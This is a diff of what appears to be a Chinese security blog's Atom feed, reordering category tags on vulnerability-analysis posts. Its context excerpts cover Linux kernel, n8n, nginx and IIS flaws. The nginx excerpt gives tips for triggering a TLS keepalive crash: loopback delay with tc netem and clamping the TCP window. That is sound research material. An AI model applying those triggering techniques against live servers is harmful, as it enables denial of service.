 &lt;p&gt;同一串数字在 512 扇区设备上全是合法路径， &lt;code&gt;&amp;#123;512,8192&amp;#125;&lt;/code&gt;  是常规擦除， &lt;code&gt;&amp;#123;0,0&amp;#125;&lt;/code&gt;  则是那个 0 字节漏洞。换成 4K 扇区之后，只要校验还在 truncate 后面，就算返回了错误码，缓存也照样已经被动过了。&lt;/p&gt;
 </content>
-        <category term="漏洞分析" />
         <category term="漏洞复现" />
+        <category term="漏洞分析" />
         <category term="CVE-2026-143665" />
         <category term="Linux内核" />
         <category term="BLKSECDISCARD" />
@@ -2146,8 +2315,8 @@
 &lt;/ul&gt;
 &lt;p&gt;这两个问题分别出在沙箱边界拷贝和 HTTP 选项校验上：前者将复制范围限制到视图的  &lt;code&gt;byteLength&lt;/code&gt; ，后者将允许透传的  &lt;code&gt;agentOptions&lt;/code&gt;  键收敛成显式白名单。&lt;/p&gt;
 </content>
-        <category term="漏洞分析" />
         <category term="OpenSSL" />
+        <category term="漏洞分析" />
         <category term="n8n" />
         <category term="Node.js" />
         <category term="isolated-vm" />
@@ -3107,8 +3276,8 @@
 &lt;h3 id=&#34;当前复现进度&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#当前复现进度&#34;&gt;#&lt;/a&gt; 当前复现进度&lt;/h3&gt;
 &lt;p&gt;自然路径的前半段尚未在回环环境中触发：900 组随机参数加逐字节扫描， &lt;code&gt;SSL_read: want write&lt;/code&gt;  计数一直为 0，所以端到端命中 27 字节窗口这一步仍待验证。不过后半段已经在测试构建里实测确认：通过故障注入把  &lt;code&gt;saved_write_handler&lt;/code&gt;  保留进 keepalive，再触发一次  &lt;code&gt;SSL_ERROR_WANT_READ&lt;/code&gt; ，1.30.8 会稳定触发 SIGSEGV（core 文件中  &lt;code&gt;ngx_http_request_handler&lt;/code&gt;  的  &lt;code&gt;r-&amp;gt;write_event_handler(r)&lt;/code&gt;  跳转到  &lt;code&gt;0x1&lt;/code&gt; ），1.30.9 则因为  &lt;code&gt;c-&amp;gt;write-&amp;gt;handler == ngx_ssl_write_handler&lt;/code&gt;  判断为  &lt;code&gt;match=0&lt;/code&gt;  而安全忽略。如果后续想进一步击中前半段，可以尝试三个思路：把 404 的 error_page 文件按 1 字节步进在同一连接里循环测试，减少建连时的窗口波动；用  &lt;code&gt;tc netem&lt;/code&gt;  给回环接口加几十毫秒延迟让发送窗口停滞在零；或者把客户端的  &lt;code&gt;TCP_WINDOW_CLAMP&lt;/code&gt;  压到 128 字节以下，把窗口变化粒度降到字节级。一旦成功命中，日志里会先出现  &lt;code&gt;SSL_read: want write&lt;/code&gt; 。&lt;/p&gt;
 </content>
-        <category term="nginx" />
         <category term="漏洞分析" />
+        <category term="nginx" />
         <category term="TLS 1.3" />
         <category term="CVE-2026-141128" />
         <category term="事件驱动" />
@@ -3223,8 +3392,8 @@
 &lt;p&gt;装完补丁记得重启并重新核对 DLL 实际版本号，不要只看「已安装、待重启」的状态。12 月同一周期还有 CVE-2026-105519（12 月 10 日带外更新）和 http.sys 的 iis2bleed（CVE-2026-145705，可泄漏 &lt;span class=&#34;exturl&#34; data-url=&#34;aHR0cDovL0FTUC5ORVQ=&#34;&gt;ASP.NET&lt;/span&gt; machine key），建议一并修补。如果确认机器已经被入侵，先断网再重启，保留好  &lt;code&gt;C:\Windows\TEMP\o_*.txt&lt;/code&gt;  和 IIS 日志，排查 webroot 中新出现的 aspx 文件和异常计划任务，最后同时更换应用池账号口令和 &lt;span class=&#34;exturl&#34; data-url=&#34;aHR0cDovL0FTUC5ORVQ=&#34;&gt;ASP.NET&lt;/span&gt; machine key。&lt;/p&gt;
 &lt;p&gt;&lt;img data-src=&#34;/uploads/2026/12/1797970134033-48yoo-nemesiis_chain.png&#34; alt=&#34;NemesIIS 三段 gadget 链&#34; /&gt;&lt;/p&gt;
 </content>
-        <category term="漏洞分析" />
         <category term="RCE" />
+        <category term="漏洞分析" />
         <category term="CVE-2026-142748" />
         <category term="IIS" />
         <category term="ASP.NET" />
